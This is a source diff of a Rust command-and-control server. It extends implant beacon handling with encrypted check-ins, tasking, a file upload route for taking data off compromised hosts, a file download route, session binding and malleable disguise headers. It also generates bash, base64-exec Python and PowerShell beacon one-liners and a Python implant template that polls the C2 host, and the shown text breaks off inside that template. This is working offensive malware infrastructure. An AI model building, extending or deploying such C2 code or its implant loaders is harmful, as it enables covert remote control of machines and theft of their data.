@@ -7,11 +7,11 @@ use std::time::Duration;
 use aes_gcm::aead::{Aead, KeyInit};
 use aes_gcm::{Aes256Gcm, Nonce};
 use axum::Json;
-use axum::body::Body;
+use axum::body::{to_bytes, Body};
 use axum::extract::ws::{Message, WebSocket, WebSocketUpgrade};
 use axum::extract::{FromRequestParts, Multipart, Path, Query, Request, State};
 use axum::response::Response;
-use axum::http::{HeaderMap, HeaderValue, header};
+use axum::http::{HeaderMap, HeaderName, HeaderValue, header};
 use axum::middleware::Next;
 use axum::response::IntoResponse;
 use axum::routing::{get, post};
@@ -21,6 +21,7 @@ use rand::RngCore;
 use serde_json::{json, Value};
 use sha2::{Digest, Sha256};
 use sqlx::Row;
+use subtle::ConstantTimeEq;
 use tokio::io::{AsyncReadExt, AsyncWriteExt};
 use tokio::net::TcpListener;
 use tokio::sync::watch;
@@ -178,6 +179,267 @@ struct BeaconRuntime {
     listener_id: String,
     token_hash: String,
     encryption_key: String,
+    response_headers: Vec<(HeaderName, HeaderValue)>,
+}
+
+fn constant_time_equal(left: &str, right: &str) -> bool {
+    left.as_bytes().ct_eq(right.as_bytes()).into()
+}
+
+fn is_plaintext_client(headers: &HeaderMap) -> bool {
+    let content_type = headers
+        .get(header::CONTENT_TYPE)
+        .and_then(|value| value.to_str().ok())
+        .unwrap_or_default();
+    let accept = headers
+        .get(header::ACCEPT)
+        .and_then(|value| value.to_str().ok())
+        .unwrap_or_default();
+    let user_agent = headers
+        .get(header::USER_AGENT)
+        .and_then(|value| value.to_str().ok())
+        .unwrap_or_default();
+    content_type.to_ascii_lowercase().contains("application/json")
+        || accept.to_ascii_lowercase().contains("application/json")
+        || user_agent.to_ascii_lowercase().contains("curl/")
+}
+
+fn session_token(headers: &HeaderMap) -> Option<&str> {
+    headers
+        .get("x-session-token")
+        .and_then(|value| value.to_str().ok())
+        .map(str::trim)
+        .filter(|value| (32..=256).contains(&value.len()))
+}
+
+fn apply_profile_headers(runtime: &BeaconRuntime, response: &mut Response) {
+    for (name, value) in &runtime.response_headers {
+        if !response.headers().contains_key(name) {
+            response.headers_mut().insert(name.clone(), value.clone());
+        }
+    }
+}
+
+fn plain_response(runtime: &BeaconRuntime, payload: Value) -> Response {
+    let mut response = Json(payload).into_response();
+    apply_profile_headers(runtime, &mut response);
+    response
+}
+
+fn encoded_response(
+    runtime: &BeaconRuntime,
+    encrypted: bool,
+    payload: Value,
+) -> Result<Response, ApiError> {
+    if !encrypted {
+        return Ok(plain_response(runtime, payload));
+    }
+    let encoded = encrypt_payload(&runtime.encryption_key, payload.to_string().as_bytes())?;
+    let mut response = Response::new(Body::from(encoded));
+    response.headers_mut().insert(
+        header::CONTENT_TYPE,
+        HeaderValue::from_static("application/octet-stream"),
+    );
+    apply_profile_headers(runtime, &mut response);
+    Ok(response)
+}
+
+async fn decode_beacon_json(
+    runtime: &BeaconRuntime,
+    headers: &HeaderMap,
+    body: Body,
+    limit: usize,
+) -> Result<(Value, bool), ApiError> {
+    let bytes = to_bytes(body, limit)
+        .await
+        .map_err(|_| ApiError::BadRequest("beacon request body is too large or invalid".into()))?;
+    let try_encrypted = || -> Result<Value, ApiError> {
+        let encoded = std::str::from_utf8(&bytes)
+            .map_err(|_| ApiError::BadRequest("encrypted beacon body is not UTF-8".into()))?;
+        let plaintext = decrypt_payload(&runtime.encryption_key, encoded.trim())?;
+        serde_json::from_slice(&plaintext)
+            .map_err(|_| ApiError::BadRequest("invalid decrypted beacon JSON".into()))
+    };
+    if is_plaintext_client(headers) {
+        if let Ok(payload) = serde_json::from_slice::<Value>(&bytes) {
+            return Ok((payload, false));
+        }
+        return Ok((try_encrypted()?, true));
+    }
+    if let Ok(payload) = try_encrypted() {
+        return Ok((payload, true));
+    }
+    serde_json::from_slice::<Value>(&bytes)
+        .map(|payload| (payload, false))
+        .map_err(|_| ApiError::BadRequest("invalid beacon request body".into()))
+}
+
+async fn decode_beacon_upload(
+    runtime: &BeaconRuntime,
+    headers: &HeaderMap,
+    body: Body,
+) -> Result<(Vec<u8>, bool), ApiError> {
+    let bytes = to_bytes(body, 256 * 1024 * 1024)
+        .await
+        .map_err(|_| ApiError::BadRequest("beacon upload is too large or invalid".into()))?;
+    if !is_plaintext_client(headers)
+        && let Ok(encoded) = std::str::from_utf8(&bytes)
+        && let Ok(plaintext) = decrypt_payload(&runtime.encryption_key, encoded.trim())
+    {
+        return Ok((plaintext, true));
+    }
+    if let Ok(payload) = serde_json::from_slice::<Value>(&bytes)
+        && let Some(encoded) = payload.get("data_b64").and_then(Value::as_str)
+    {
+        let decoded = base64::engine::general_purpose::STANDARD
+            .decode(encoded.trim())
+            .map_err(|_| ApiError::BadRequest("invalid base64 upload body".into()))?;
+        return Ok((decoded, false));
+    }
+    Ok((bytes.to_vec(), false))
+}
+
+async fn bind_http_identity(
+    runtime: &BeaconRuntime,
+    implant_uuid: &str,
+    headers: &HeaderMap,
+) -> Result<(), ApiError> {
+    let token = session_token(headers)
+        .ok_or_else(|| ApiError::Unauthorized("invalid implant session token".into()))?;
+    let digest = listener_token_hash(token);
+    sqlx::query(
+        "INSERT INTO c2_http_session_auth (implant_uuid, listener_id, token_hash) SELECT ?, ?, ? WHERE NOT EXISTS (SELECT 1 FROM c2_sessions WHERE implant_uuid = ?) ON CONFLICT(implant_uuid) DO NOTHING",
+    )
+    .bind(implant_uuid)
+    .bind(&runtime.listener_id)
+    .bind(&digest)
+    .bind(implant_uuid)
+    .execute(runtime.app.db.pool())
+    .await
+    .map_err(DatabaseError::from)?;
+    verify_http_identity(runtime, implant_uuid, headers)
+        .await?
+        .then_some(())
+        .ok_or_else(|| ApiError::Unauthorized("invalid implant session token".into()))
+}
+
+async fn verify_http_identity(
+    runtime: &BeaconRuntime,
+    implant_uuid: &str,
+    headers: &HeaderMap,
+) -> Result<bool, ApiError> {
+    let Some(token) = session_token(headers) else {
+        return Ok(false);
+    };
+    let row = sqlx::query(
+        "SELECT listener_id, token_hash FROM c2_http_session_auth WHERE implant_uuid = ?",
+    )
+    .bind(implant_uuid)
+    .fetch_optional(runtime.app.db.pool())
+    .await
+    .map_err(DatabaseError::from)?;
+    let Some(row) = row else {
+        return Ok(false);
+    };
+    let listener_id = row.get::<String, _>("listener_id");
+    let stored = row.get::<String, _>("token_hash");
+    Ok(listener_id == runtime.listener_id
+        && constant_time_equal(&stored, &listener_token_hash(token)))
+}
+
+fn beacon_implant_uuid(runtime: &BeaconRuntime, headers: &HeaderMap, payload: &Value) -> String {
+    let supplied = text(payload, "implant_uuid");
+    let supplied = if supplied.is_empty() {
+        text(payload, "uuid")
+    } else {
+        supplied
+    };
+    if !supplied.is_empty() {
+        return supplied;
+    }
+    let user_agent = headers
+        .get(header::USER_AGENT)
+        .and_then(|value| value.to_str().ok())
+        .unwrap_or_default();
+    let token = session_token(headers).unwrap_or_default();
+    let digest = listener_token_hash(&format!(
+        "{}{}{}",
+        runtime.listener_id, user_agent, token
+    ));
+    format!("http_{}", &digest[..24])
+}
+
+async fn task_session_identity(
+    runtime: &BeaconRuntime,
+    task_id: &str,
+) -> Result<Option<String>, ApiError> {
+    let row = sqlx::query(
+        "SELECT s.implant_uuid FROM c2_tasks t JOIN c2_sessions s ON s.id = t.session_id WHERE t.id = ? AND s.listener_id = ?",
+    )
+    .bind(task_id)
+    .bind(&runtime.listener_id)
+    .fetch_optional(runtime.app.db.pool())
+    .await
+    .map_err(DatabaseError::from)?;
+    Ok(row.map(|row| row.get::<String, _>("implant_uuid")))
+}
+
+async fn file_identities(
+    runtime: &BeaconRuntime,
+    file_id: &str,
+) -> Result<Vec<String>, ApiError> {
+    let rows = sqlx::query(
+        "SELECT DISTINCT s.implant_uuid FROM c2_tasks t JOIN c2_sessions s ON s.id = t.session_id WHERE s.listener_id = ? AND json_valid(t.payload_json) AND json_extract(t.payload_json, '$.file_id') = ?",
+    )
+    .bind(&runtime.listener_id)
+    .bind(file_id)
+    .fetch_all(runtime.app.db.pool())
+    .await
+    .map_err(DatabaseError::from)?;
+    Ok(rows
+        .into_iter()
+        .map(|row| row.get::<String, _>("implant_uuid"))
+        .collect())
+}
+
+async fn listener_profile_response_headers(
+    state: &AppState,
+    row: &sqlx::sqlite::SqliteRow,
+) -> Vec<(HeaderName, HeaderValue)> {
+    let profile_id = row
+        .try_get::<Option<String>, _>("profile_id")
+        .ok()
+        .flatten()
+        .filter(|value| !value.trim().is_empty());
+    let Some(profile_id) = profile_id else {
+        return Vec::new();
+    };
+    let Ok(Some(profile)) = sqlx::query(
+        "SELECT response_headers_json FROM c2_profiles WHERE id = ?",
+    )
+    .bind(profile_id)
+    .fetch_optional(state.db.pool())
+    .await
+    else {
+        return Vec::new();
+    };
+    let raw = profile
+        .try_get::<Option<String>, _>("response_headers_json")
+        .ok()
+        .flatten()
+        .unwrap_or_default();
+    let Ok(Value::Object(headers)) = serde_json::from_str::<Value>(&raw) else {
+        return Vec::new();
+    };
+    headers
+        .into_iter()
+        .filter_map(|(name, value)| {
+            let value = value.as_str()?;
+            let name = HeaderName::from_bytes(name.as_bytes()).ok()?;
+            let value = HeaderValue::from_str(value).ok()?;
+            Some((name, value))
+        })
+        .collect()
 }
 
 fn configured_path(payload: &Value, key: &str, default: &str) -> String {
@@ -188,6 +450,38 @@ fn configured_path(payload: &Value, key: &str, default: &str) -> String {
         .filter(|value| !value.is_empty())
         .unwrap_or(default)
         .to_owned()
+}
+
+fn safe_task_id(value: &str) -> bool {
+    !value.is_empty()
+        && value.len() <= 128
+        && value
+            .chars()
+            .all(|character| character.is_ascii_alphanumeric() || matches!(character, '-' | '_'))
+}
+
+fn normalized_blob_suffix(value: &str) -> Option<String> {
+    let value = value.trim();
+    if value.is_empty() {
+        return Some(".bin".into());
+    }
+    let suffix = if value.starts_with('.') {
+        value.to_owned()
+    } else {
+        format!(".{value}")
+    };
+    let body = suffix.strip_prefix('.')?;
+    let mut characters = body.chars();
+    let first = characters.next()?;
+    if first.is_ascii_alphanumeric()
+        && characters.all(|character| {
+            character.is_ascii_alphanumeric() || matches!(character, '_' | '-')
+        })
+    {
+        Some(suffix)
+    } else {
+        None
+    }
 }
 
 fn validate_route_path(value: &str) -> Result<String, ApiError> {
@@ -208,6 +502,10 @@ fn validate_route_path(value: &str) -> Result<String, ApiError> {
     Ok(value.to_owned())
 }
 
+fn file_route(path: &str) -> String {
+    format!("{}/{{*file_id}}", path.trim_end_matches('/'))
+}
+
 fn beacon_authorized(headers: &HeaderMap, expected_hash: &str) -> bool {
     let token = headers
         .get(header::AUTHORIZATION)
@@ -217,9 +515,14 @@ fn beacon_authorized(headers: &HeaderMap, expected_hash: &str) -> bool {
             headers
                 .get("x-implant-token")
                 .and_then(|value| value.to_str().ok())
+        })
+        .or_else(|| {
+            headers
+                .get(header::COOKIE)
+                .and_then(|value| value.to_str().ok())
         });
     token.is_some_and(|token| {
-        hex::encode(Sha256::digest(token.as_bytes())) == expected_hash
+        constant_time_equal(&listener_token_hash(token), expected_hash)
     })
 }
 
@@ -288,8 +591,10 @@ fn session_json(row: &sqlx::sqlite::SqliteRow) -> Value {
 }
 
 fn task_json(row: &sqlx::sqlite::SqliteRow) -> Value {
+    let id = row.get::<String, _>("id");
     json!({
-        "id": row.get::<String, _>("id"),
+        "id": id,
+        "task_id": id,
         "session_id": row.get::<String, _>("session_id"),
         "task_type": row.get::<String, _>("task_type"),
         "payload": serde_json::from_str::<Value>(&row.get::<String, _>("payload_json")).unwrap_or_else(|_| json!({})),
@@ -777,6 +1082,17 @@ async fn start_listener(
         "beacon_result_path",
         "/result",
     ))?;
+    let upload_path = validate_route_path(&configured_path(
+        &config,
+        "beacon_upload_path",
+        "/upload",
+    ))?;
+    let file_path = validate_route_path(&configured_path(
+        &config,
+        "beacon_file_path",
+        "/file/",
+    ))?;
+    let file_route = file_route(&file_path);
     let bind_host = row.get::<String, _>("bind_host");
     let bind_port = row.get::<i64, _>("bind_port");
     let bind_address = format!("{bind_host}:{bind_port}");
@@ -806,16 +1122,20 @@ async fn start_listener(
     }
     let token = listener_implant_token(&state, &row).await?;
     let encryption_key = listener_encryption_key(&state, &id, &row).await?;
+    let response_headers = listener_profile_response_headers(&state, &row).await;
     let runtime = BeaconRuntime {
         app: state.clone(),
         listener_id: id.clone(),
         token_hash: listener_token_hash(&token),
         encryption_key,
+        response_headers,
     };
     let app = Router::new()
         .route(&checkin_path, post(beacon_checkin))
         .route(&tasks_path, get(beacon_tasks))
         .route(&result_path, post(beacon_result))
+        .route(&upload_path, post(beacon_upload))
+        .route(&file_route, get(beacon_file))
         .with_state(runtime);
     let serve_state = state.clone();
     let serve_id = id.clone();
@@ -878,6 +1198,8 @@ async fn start_listener(
             "check_in_path": checkin_path,
             "tasks_path": tasks_path,
             "result_path": result_path,
+            "upload_path": upload_path,
+            "file_path": file_path,
         }),
     )
     .await;
@@ -927,6 +1249,11 @@ async fn start_https_listener(
         validate_route_path(&configured_path(&config, "beacon_tasks_path", "/tasks"))?;
     let result_path =
         validate_route_path(&configured_path(&config, "beacon_result_path", "/result"))?;
+    let upload_path =
+        validate_route_path(&configured_path(&config, "beacon_upload_path", "/upload"))?;
+    let file_path =
+        validate_route_path(&configured_path(&config, "beacon_file_path", "/file/"))?;
+    let file_route = file_route(&file_path);
     let bind_address = format!(
         "{}:{}",
         row.get::<String, _>("bind_host"),
@@ -967,16 +1294,20 @@ async fn start_https_listener(
         .map_err(|error| ApiError::BadRequest(format!("invalid TLS certificate or key: {error}")))?;
     let token = listener_implant_token(state, row).await?;
     let encryption_key = listener_encryption_key(state, id, row).await?;
+    let response_headers = listener_profile_response_headers(state, row).await;
     let runtime = BeaconRuntime {
         app: state.clone(),
         listener_id: id.to_owned(),
         token_hash: listener_token_hash(&token),
         encryption_key,
+        response_headers,
     };
     let app = Router::new()
         .route(&checkin_path, post(beacon_checkin))
         .route(&tasks_path, get(beacon_tasks))
         .route(&result_path, post(beacon_result))
+        .route(&upload_path, post(beacon_upload))
+        .route(&file_route, get(beacon_file))
         .with_state(runtime);
     let generation = Uuid::new_v4().to_string();
     let (stop_tx, mut stop_rx) = watch::channel(false);
@@ -1100,6 +1431,7 @@ async fn start_websocket_listener(
         listener_id: id.to_owned(),
         token_hash: listener_token_hash(&token),
         encryption_key,
+        response_headers: Vec::new(),
     };
     let generation = Uuid::new_v4().to_string();
     let (stop_tx, mut stop_rx) = watch::channel(false);
@@ -1206,6 +1538,7 @@ async fn start_tcp_listener(
         listener_id: id.to_owned(),
         token_hash: listener_token_hash(&token),
         encryption_key,
+        response_headers: Vec::new(),
     };
     let generation = Uuid::new_v4().to_string();
     let (stop_tx, mut stop_rx) = watch::channel(false);
@@ -1288,6 +1621,7 @@ async fn start_tcp_listener(
 
 fn task_envelope(task: &Value) -> Value {
     json!({
+        "id": task.get("id").cloned().unwrap_or(Value::Null),
         "task_id": task.get("id").cloned().unwrap_or(Value::Null),
         "task_type": task.get("task_type").cloned().unwrap_or(Value::Null),
         "payload": task.get("payload").cloned().unwrap_or_else(|| json!({})),
@@ -1715,16 +2049,35 @@ async fn handle_legacy_tcp_shell(
 async fn beacon_checkin(
     axum::extract::State(runtime): axum::extract::State<BeaconRuntime>,
     headers: HeaderMap,
-    Json(payload): Json<Value>,
-) -> Result<Json<Value>, ApiError> {
+    body: Body,
+) -> Result<Response, ApiError> {
     if !beacon_authorized(&headers, &runtime.token_hash) {
         return Err(ApiError::Unauthorized(
             "invalid implant credentials".into(),
         ));
     }
-    Ok(Json(
-        ingest_beacon_checkin(runtime, &headers, payload, true).await?,
-    ))
+    let (mut payload, encrypted) =
+        decode_beacon_json(&runtime, &headers, body, 1024 * 1024).await?;
+    let implant_uuid = beacon_implant_uuid(&runtime, &headers, &payload);
+    if implant_uuid.len() > 256 {
+        return Err(ApiError::BadRequest("implant_uuid is too long".into()));
+    }
+    bind_http_identity(&runtime, &implant_uuid, &headers).await?;
+    payload["implant_uuid"] = Value::String(implant_uuid);
+    let mut response =
+        ingest_beacon_checkin(runtime.clone(), &headers, payload, !encrypted).await?;
+    let sleep_seconds = response
+        .get("sleep_seconds")
+        .and_then(Value::as_i64)
+        .unwrap_or(5);
+    let jitter_percent = response
+        .get("jitter_percent")
+        .and_then(Value::as_i64)
+        .unwrap_or(0);
+    response["next_sleep"] = json!(sleep_seconds);
+    response["next_jitter"] = json!(jitter_percent);
+    response["server_time"] = json!(chrono::Utc::now().timestamp_millis());
+    encoded_response(&runtime, encrypted, response)
 }
 
 async fn ingest_beacon_checkin(
@@ -1847,8 +2200,10 @@ async fn ingest_beacon_checkin(
         .map_err(DatabaseError::from)?;
         session_id
     };
-    let task = if consume_task {
-        take_next_task(&runtime.app, &session_id).await?
+    let (task, has_tasks) = if consume_task {
+        let task = take_next_task(&runtime.app, &session_id).await?;
+        let has_tasks = task.is_some();
+        (task, has_tasks)
     } else {
         let queued = sqlx::query_scalar::<_, i64>(
             "SELECT COUNT(*) FROM c2_tasks WHERE session_id = ? AND status = 'queued'",
@@ -1857,11 +2212,7 @@ async fn ingest_beacon_checkin(
         .fetch_one(runtime.app.db.pool())
         .await
         .map_err(DatabaseError::from)?;
-        if queued > 0 {
-            Some(json!({ "queued": queued }))
-        } else {
-            None
-        }
+        (None, queued > 0)
     };
     emit_event(
         &runtime.app,
@@ -1870,16 +2221,19 @@ async fn ingest_beacon_checkin(
         Some(&session_id),
         task.as_ref().and_then(|value| value["id"].as_str()),
         "beacon checked in",
-        json!({"listener_id": runtime.listener_id, "has_tasks": task.is_some()}),
+        json!({"listener_id": runtime.listener_id, "has_tasks": has_tasks}),
     )
     .await;
-    Ok(json!({
+    let mut response = json!({
         "session_id": session_id,
         "sleep_seconds": sleep_seconds,
         "jitter_percent": jitter_percent,
-        "has_tasks": task.is_some(),
-        "task": task,
-    }))
+        "has_tasks": has_tasks,
+    });
+    if let Some(task) = task {
+        response["task"] = task;
+    }
+    Ok(response)
 }
 
 async fn take_next_task(app: &AppState, session_id: &str) -> Result<Option<Value>, ApiError> {
@@ -1913,7 +2267,7 @@ async fn beacon_tasks(
     axum::extract::State(runtime): axum::extract::State<BeaconRuntime>,
     headers: HeaderMap,
     Query(query): Query<HashMap<String, String>>,
-) -> Result<Json<Value>, ApiError> {
+) -> Result<Response, ApiError> {
     if !beacon_authorized(&headers, &runtime.token_hash) {
         return Err(ApiError::Unauthorized(
             "invalid implant credentials".into(),
@@ -1924,38 +2278,132 @@ async fn beacon_tasks(
         .map(String::as_str)
         .filter(|value| !value.is_empty())
         .ok_or_else(|| ApiError::BadRequest("session_id is required".into()))?;
-    let belongs = sqlx::query_scalar::<_, i64>(
-        "SELECT COUNT(*) FROM c2_sessions WHERE id = ? AND listener_id = ?",
+    let implant_uuid = sqlx::query_scalar::<_, String>(
+        "SELECT implant_uuid FROM c2_sessions WHERE id = ? AND listener_id = ?",
     )
     .bind(session_id)
     .bind(&runtime.listener_id)
-    .fetch_one(runtime.app.db.pool())
+    .fetch_optional(runtime.app.db.pool())
     .await
-    .map_err(DatabaseError::from)?;
-    if belongs == 0 {
-        return Err(ApiError::NotFound("session not found".into()));
+    .map_err(DatabaseError::from)?
+    .ok_or_else(|| ApiError::NotFound("session not found".into()))?;
+    if !verify_http_identity(&runtime, &implant_uuid, &headers).await? {
+        return Err(ApiError::Unauthorized(
+            "invalid implant session token".into(),
+        ));
     }
-    let mut tasks = Vec::new();
-    for _ in 0..10 {
-        let Some(task) = take_next_task(&runtime.app, session_id).await? else {
-            break;
-        };
-        tasks.push(task);
-    }
-    Ok(Json(json!({"tasks": tasks})))
+    let tasks = take_task_envelopes(&runtime.app, session_id, 50).await?;
+    let encrypted = !is_plaintext_client(&headers);
+    encoded_response(&runtime, encrypted, json!({"tasks": tasks}))
 }
 
 async fn beacon_result(
     axum::extract::State(runtime): axum::extract::State<BeaconRuntime>,
     headers: HeaderMap,
-    Json(payload): Json<Value>,
-) -> Result<Json<Value>, ApiError> {
+    body: Body,
+) -> Result<Response, ApiError> {
     if !beacon_authorized(&headers, &runtime.token_hash) {
         return Err(ApiError::Unauthorized(
             "invalid implant credentials".into(),
         ));
     }
-    Ok(Json(apply_beacon_result(&runtime, &payload).await?))
+    let (payload, encrypted) =
+        decode_beacon_json(&runtime, &headers, body, 64 * 1024 * 1024).await?;
+    let task_id = required(&payload, "task_id")?;
+    let implant_uuid = task_session_identity(&runtime, &task_id)
+        .await?
+        .ok_or_else(|| ApiError::NotFound("task not found".into()))?;
+    if !verify_http_identity(&runtime, &implant_uuid, &headers).await? {
+        return Err(ApiError::Unauthorized(
+            "invalid implant session token".into(),
+        ));
+    }
+    let response = apply_beacon_result(&runtime, &payload).await?;
+    encoded_response(&runtime, encrypted, response)
+}
+
+async fn beacon_upload(
+    axum::extract::State(runtime): axum::extract::State<BeaconRuntime>,
+    headers: HeaderMap,
+    Query(query): Query<HashMap<String, String>>,
+    body: Body,
+) -> Result<Response, ApiError> {
+    if !beacon_authorized(&headers, &runtime.token_hash) {
+        return Err(ApiError::Unauthorized(
+            "invalid implant credentials".into(),
+        ));
+    }
+    let task_id = query
+        .get("task_id")
+        .map(String::as_str)
+        .filter(|value| safe_task_id(value))
+        .ok_or_else(|| ApiError::BadRequest("valid task_id is required".into()))?;
+    let implant_uuid = task_session_identity(&runtime, task_id)
+        .await?
+        .ok_or_else(|| ApiError::NotFound("task not found".into()))?;
+    if !verify_http_identity(&runtime, &implant_uuid, &headers).await? {
+        return Err(ApiError::Unauthorized(
+            "invalid implant session token".into(),
+        ));
+    }
+    let (data, encrypted) = decode_beacon_upload(&runtime, &headers, body).await?;
+    let directory = payload_dir(&runtime.app).join("uploads");
+    tokio::fs::create_dir_all(&directory)
+        .await
+        .map_err(|error| ApiError::Internal(error.to_string()))?;
+    let path = directory.join(format!("{task_id}.bin"));
+    tokio::fs::write(&path, &data)
+        .await
+        .map_err(|error| ApiError::Internal(error.to_string()))?;
+    encoded_response(
+        &runtime,
+        encrypted,
+        json!({"ok": 1, "size": data.len()}),
+    )
+}
+
+async fn beacon_file(
+    axum::extract::State(runtime): axum::extract::State<BeaconRuntime>,
+    headers: HeaderMap,
+    Path(file_id): Path<String>,
+) -> Result<Response, ApiError> {
+    if !beacon_authorized(&headers, &runtime.token_hash) {
+        return Err(ApiError::Unauthorized(
+            "invalid implant credentials".into(),
+        ));
+    }
+    let file_id = file_id.trim_start_matches('/');
+    let file_id = file_id.strip_suffix(".bin").unwrap_or(file_id);
+    if !safe_task_id(file_id) {
+        return Err(ApiError::NotFound("file not found".into()));
+    }
+    let mut authorized = false;
+    for implant_uuid in file_identities(&runtime, file_id).await? {
+        if verify_http_identity(&runtime, &implant_uuid, &headers).await? {
+            authorized = true;
+            break;
+        }
+    }
+    if !authorized {
+        return Err(ApiError::Unauthorized(
+            "invalid implant session token".into(),
+        ));
+    }
+    let data = tokio::fs::read(
+        payload_dir(&runtime.app)
+            .join("downstream")
+            .join(format!("{file_id}.bin")),
+    )
+    .await
+    .map_err(|_| ApiError::NotFound("file not found".into()))?;
+    let encrypted = !is_plaintext_client(&headers);
+    encoded_response(
+        &runtime,
+        encrypted,
+        json!({
+            "file_data": base64::engine::general_purpose::STANDARD.encode(data),
+        }),
+    )
 }
 
 async fn apply_beacon_result(
@@ -1986,23 +2434,69 @@ async fn apply_beacon_result(
             _ => return Err(ApiError::BadRequest("invalid task result status".into())),
         }
     };
-    let result_text = match payload.get("result").or_else(|| payload.get("output")) {
+    let mut result_text = match payload.get("result").or_else(|| payload.get("output")) {
         Some(Value::String(value)) => value.clone(),
         Some(value) if !value.is_null() => value.to_string(),
         _ => text(payload, "result_text"),
     };
-    let error_text = text(payload, "error");
+    if result_text.is_empty()
+        && let Some(encoded) = payload.get("output_b64").and_then(Value::as_str)
+        && let Ok(bytes) = base64::engine::general_purpose::STANDARD.decode(encoded.trim())
+    {
+        result_text = String::from_utf8_lossy(&bytes).into_owned();
+    }
+    let mut error_text = text(payload, "error");
+    if error_text.is_empty()
+        && let Some(encoded) = payload.get("error_b64").and_then(Value::as_str)
+        && let Ok(bytes) = base64::engine::general_purpose::STANDARD.decode(encoded.trim())
+    {
+        error_text = String::from_utf8_lossy(&bytes).into_owned();
+    }
     let duration_ms = payload
         .get("duration_ms")
         .and_then(Value::as_i64)
+        .or_else(|| {
+            let started = payload.get("started_at").and_then(Value::as_i64)?;
+            let ended = payload.get("ended_at").and_then(Value::as_i64)?;
+            (ended >= started).then_some(ended - started)
+        })
         .unwrap_or(0)
         .max(0);
+    let result_blob_path = if let Some(encoded) = payload.get("blob_b64").and_then(Value::as_str)
+        && !encoded.trim().is_empty()
+    {
+        let suffix = normalized_blob_suffix(
+            payload
+                .get("blob_suffix")
+                .and_then(Value::as_str)
+                .unwrap_or_default(),
+        )
+        .ok_or_else(|| ApiError::BadRequest("invalid result blob suffix".into()))?;
+        let bytes = base64::engine::general_purpose::STANDARD
+            .decode(encoded.trim())
+            .map_err(|_| ApiError::BadRequest("invalid result blob encoding".into()))?;
+        if !safe_task_id(&task_id) {
+            return Err(ApiError::BadRequest("invalid task id".into()));
+        }
+        let directory = payload_dir(&runtime.app).join("results");
+        tokio::fs::create_dir_all(&directory)
+            .await
+            .map_err(|error| ApiError::Internal(error.to_string()))?;
+        let path = directory.join(format!("{task_id}{suffix}"));
+        tokio::fs::write(&path, &bytes)
+            .await
+            .map_err(|error| ApiError::Internal(error.to_string()))?;
+        Some(path.to_string_lossy().to_string())
+    } else {
+        None
+    };
     let now = sqlite_time_now();
     sqlx::query(
-        "UPDATE c2_tasks SET status = ?, result_text = ?, error = ?, completed_at = ?, duration_ms = ? WHERE id = ?",
+        "UPDATE c2_tasks SET status = ?, result_text = ?, result_blob_path = COALESCE(?, result_blob_path), error = ?, completed_at = ?, duration_ms = ? WHERE id = ?",
     )
     .bind(status)
     .bind(&result_text)
+    .bind(result_blob_path.as_deref())
     .bind(if error_text.is_empty() { None } else { Some(error_text.as_str()) })
     .bind(&now)
     .bind(duration_ms)
@@ -2428,12 +2922,12 @@ async fn payload_oneliner(
     let endpoint = format!("{scheme}://{host}:{port}{checkin_path}");
     let token_assignment = format!("token={}", shell_quote(&token));
     let endpoint_assignment = format!("endpoint={}", shell_quote(&endpoint));
-    let curl = "curl -fsS -H \"Authorization: Bearer $token\" -H 'Content-Type: application/json' -d '{\"user_agent\":\"csai-oneliner\"}' \"$endpoint\"";
+    let curl = "curl -fsS -H \"Authorization: Bearer $token\" -H \"X-Session-Token: $session_token\" -H 'Content-Type: application/json' -d '{\"user_agent\":\"csai-oneliner\"}' \"$endpoint\"";
     let oneliner = match kind.as_str() {
-        "bash" => format!("{token_assignment}; {endpoint_assignment}; while true; do {curl}; sleep 5; done"),
+        "bash" => format!("{token_assignment}; {endpoint_assignment}; session_token=$(od -An -N32 -tx1 /dev/urandom | tr -d ' \\n'); while true; do {curl}; sleep 5; done"),
         "python" | "python3" => {
             let script = format!(
-                "import json,time,urllib.request\ntoken={}\nendpoint={}\nwhile True:\n request=urllib.request.Request(endpoint, data=json.dumps({{\"user_agent\":\"csai-oneliner\"}}).encode(), headers={{\"Authorization\":\"Bearer \"+token,\"Content-Type\":\"application/json\"}}, method=\"POST\")\n urllib.request.urlopen(request, timeout=15).read()\n time.sleep(5)\n",
+                "import json,time,urllib.request,uuid\ntoken={}\nendpoint={}\nsession_token=uuid.uuid4().hex\nwhile True:\n request=urllib.request.Request(endpoint, data=json.dumps({{\"user_agent\":\"csai-oneliner\"}}).encode(), headers={{\"Authorization\":\"Bearer \"+token,\"X-Session-Token\":session_token,\"Content-Type\":\"application/json\"}}, method=\"POST\")\n urllib.request.urlopen(request, timeout=15).read()\n time.sleep(5)\n",
                 serde_json::to_string(&token).unwrap_or_else(|_| "\"\"".into()),
                 serde_json::to_string(&endpoint).unwrap_or_else(|_| "\"\"".into())
             );
@@ -2441,11 +2935,11 @@ async fn payload_oneliner(
             format!("python3 -c \"import base64;exec(base64.b64decode('{encoded}'))\"")
         }
         "powershell" => format!(
-            "$token={}; $endpoint={}; while ($true) {{ Invoke-WebRequest -Uri $endpoint -Method Post -Headers @{{Authorization=\"Bearer $token\"}} -ContentType 'application/json' -Body '{{\"user_agent\":\"csai-oneliner\"}}'; Start-Sleep 5 }}",
+            "$token={}; $endpoint={}; $sessionToken=[guid]::NewGuid().ToString('N'); while ($true) {{ Invoke-WebRequest -Uri $endpoint -Method Post -Headers @{{Authorization=\"Bearer $token\";\"X-Session-Token\"=$sessionToken}} -ContentType 'application/json' -Body '{{\"user_agent\":\"csai-oneliner\"}}'; Start-Sleep 5 }}",
             powershell_quote(&token),
             powershell_quote(&endpoint)
         ),
-        "curl_beacon" => format!("{token_assignment}; {endpoint_assignment}; {curl}"),
+        "curl_beacon" => format!("{token_assignment}; {endpoint_assignment}; session_token=$(od -An -N32 -tx1 /dev/urandom | tr -d ' \\n'); {curl}"),
         _ => return Err(ApiError::BadRequest("unsupported oneliner kind".into())),
     };
     Ok(Json(json!({
@@ -2470,13 +2964,17 @@ fn python_beacon_script(
     endpoint: &str,
     tasks_url: &str,
     result_url: &str,
+    file_url: &str,
     token: &str,
 ) -> String {
     let template = r#"#!/usr/bin/env python3
+import base64
 import json
+import os
 import platform
 import socket
 import subprocess
+import sys
 import time
 import urllib.parse
 import urllib.request
@@ -2485,11 +2983,16 @@ import uuid
 CHECK_IN = __ENDPOINT__
 TASKS_URL = __TASKS__
 RESULT_URL = __RESULT__
+FILE_URL = __FILE__
 TOKEN = __TOKEN__
 IMPLANT_ID = uuid.uuid4().hex
+SESSION_TOKEN = uuid.uuid4().hex
 
 def request_json(method, url, body=None):
-    headers = {"Authorization": "Bearer " + TOKEN}
+    headers = {
+        "Authorization": "Bearer " + TOKEN,
